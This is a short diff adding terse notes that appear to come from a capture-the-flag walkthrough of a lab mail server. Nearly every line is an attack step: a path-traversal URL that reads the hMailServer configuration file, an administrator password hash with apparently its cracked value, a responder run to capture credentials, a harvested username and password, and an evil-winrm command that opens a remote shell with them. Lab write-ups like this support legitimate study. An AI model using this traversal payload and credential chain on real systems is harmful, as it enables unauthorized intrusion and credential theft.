@@ -1,0 +1,8 @@
+mailing.htb
+http://mailing.htb/download.php?file=../../Program+Files+(x86)/hMailServer/Bin/hMailServer.INI
+administrator=841bb5acfa6779ae432fd7a4e6600ba7
+homenetworkingadministrator
+--> telnet
+$ responder
+maya:m4y4ngs4ri
+$ evil-winrm -i 10.10.10.10 -u maya -p m4y4ngs4ri
